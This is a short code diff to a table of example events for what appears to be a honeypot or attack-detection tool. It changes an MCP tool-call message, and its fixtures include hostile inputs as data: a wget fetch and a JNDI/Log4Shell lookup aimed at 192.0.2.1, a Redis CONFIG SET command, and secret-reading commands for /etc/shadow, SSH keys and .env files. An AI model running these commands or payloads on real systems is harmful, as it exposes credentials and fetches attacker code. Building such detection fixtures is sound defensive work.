@@ -30,7 +30,7 @@ const EXAMPLES: Record<string, Partial<GideonEvent>[]> = {
   "tcp-command": [{ ...TCP, Command: "CONFIG SET dir /tmp" }],
   "ftp-change": [{ ...FTP, Command: "DELE a.txt" }],
   "http-injection": [{ ...HTTP, RequestURI: "/x?cmd=wget+http://192.0.2.1/x" }, { ...HTTP, Body: "${jndi:ldap://192.0.2.1/a}" }],
-  "mcp-call": [{ Protocol: "MCP", Msg: "New MCP tool call" }],
+  "mcp-call": [{ Protocol: "MCP", Msg: "New MCP tool invocation" }, { Protocol: "MCP", Msg: "New MCP tool call" }],
   "file-read": [{ ...FTP, Command: "RETR a.txt" }, { ...HTTP, Handler: "sensitive-download" }, { ...HTTP, Metadata: { bait_template: "env-file" } }],
   "secret-read": ["cat /etc/shadow", "cat ~/.ssh/id_rsa", "head -5 .env"].map((Command) => ({ Command })),
   "file-captured": [{ Msg: "Artifact captured", Artifact: { SHA256: SHA } }, { Command: "x", ArtifactURLs: ["http://192.0.2.1/x"] }],
